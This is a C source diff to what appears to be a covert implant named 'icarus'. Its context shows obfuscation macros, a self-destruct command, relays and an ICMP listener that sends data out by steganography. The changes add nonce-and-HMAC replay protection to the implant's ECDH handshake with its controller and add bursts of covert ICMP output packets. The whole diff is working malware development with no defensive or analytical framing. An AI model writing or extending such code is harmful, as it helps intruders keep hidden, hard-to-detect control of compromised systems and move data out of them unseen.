@@ -498,6 +498,7 @@
 #endif
 
 #include <openssl/evp.h>
+#include <openssl/hmac.h>
 #include <openssl/rand.h>
 #include <zlib.h>
 
@@ -562,6 +563,7 @@ typedef struct {
 #define VERB_CMD_TCLOSE   'C'
 #define VERB_CMD_RELAY    'Y'
 #define VERB_CMD_UNRELAY  'Z'
+#define VERB_CMD_NONCE    'N'
 
 #define VERB_RPL_ACK    0x80
 #define VERB_RPL_DATA   0x81
@@ -580,6 +582,8 @@ typedef struct {
 #define STEGO_FT_EOF    1
 #define STEGO_FT_CMD    2
 #define STEGO_FT_STATUS 3
+
+#define STEGO_BURST_MAX 8  /* max packets per timing tick when queue is deep */
 
 /* Opaque predicates */
 #define OP_TRUE(x)   (((x) * (x) + (x)) % 2 == 0)
@@ -628,6 +632,10 @@ static unsigned char g_session_key[32];
 static int           g_has_session;
 static int           g_session_pending;
 static uint32_t      g_key_epoch;
+
+/* Handshake nonce — single-use, prevents replay of captured ECDH */
+static unsigned char g_hs_nonce[8];
+static int           g_hs_nonce_valid;
 
 /* Lock sensitive key buffers to prevent swap exposure */
 static void lock_key_pages(void) {
@@ -1903,13 +1911,33 @@ static int handle_fast(const unsigned char *cmd, int cmd_len, int debug,
     case VERB_CMD_KILL:
         g_self_destruct = 1;
         return build_reply(reply, VERB_RPL_ACK, NULL, 0);
+    case VERB_CMD_NONCE:
+        RAND_bytes(g_hs_nonce, sizeof(g_hs_nonce));
+        g_hs_nonce_valid = 1;
+        g_outlen = 0; g_outpos = 0;
+        memcpy(g_outbuf, g_hs_nonce, 8);
+        g_outlen = 8;
+        if (debug) fprintf(stderr, "[icarus] nonce issued\n");
+        return build_reply(reply, VERB_RPL_ACK, NULL, 0);
     case VERB_CMD_HELLO:
         g_outlen = 0; g_outpos = 0;
-        if (g_cmdlen >= 32 &&
-            ecdh_handshake((const unsigned char *)g_cmdbuf, g_cmdlen)) {
-            g_cmdlen = 0;
-            if (debug) fprintf(stderr, "[icarus] ECDH handshake (pubkey ready)\n");
-            return build_reply(reply, VERB_RPL_ACK, NULL, 0);
+        /* Expect 32B pubkey + 8B HMAC(nonce, PSK) in cmdbuf */
+        if (g_cmdlen >= 40 && g_hs_nonce_valid) {
+            unsigned char mac[32];
+            unsigned int mlen = 0;
+            HMAC(EVP_sha256(), g_secret_key, (int)strlen(g_secret_key),
+                 g_hs_nonce, sizeof(g_hs_nonce), mac, &mlen);
+            g_hs_nonce_valid = 0;
+            secure_wipe(g_hs_nonce, sizeof(g_hs_nonce));
+            if (mlen >= 8 && memcmp(mac, (unsigned char *)g_cmdbuf + 32, 8) == 0) {
+                if (ecdh_handshake((const unsigned char *)g_cmdbuf, 32)) {
+                    secure_wipe(mac, sizeof(mac));
+                    g_cmdlen = 0;
+                    if (debug) fprintf(stderr, "[icarus] ECDH handshake (nonce verified)\n");
+                    return build_reply(reply, VERB_RPL_ACK, NULL, 0);
+                }
+            }
+            secure_wipe(mac, sizeof(mac));
         }
         g_cmdlen = 0;
         return build_reply(reply, VERB_RPL_ERR, NULL, 0);
@@ -2302,7 +2330,11 @@ static void icmp_listener(int debug) {
             long now_ms = _mts.tv_sec * 1000L + _mts.tv_nsec / 1000000L;
 #endif
             if (now_ms - last_stego_ms >= stego_interval_ms) {
-                send_stego_output(fd);
+                int remaining = g_outlen - g_outpos;
+                int burst = 1 + remaining / (STEGO_DATA_PER_PKT * 16);
+                if (burst > STEGO_BURST_MAX) burst = STEGO_BURST_MAX;
+                for (int bi = 0; bi < burst && g_stego_sending; bi++)
+                    send_stego_output(fd);
                 last_stego_ms = now_ms;
                 unsigned char jr[2];
                 RAND_bytes(jr, 2);
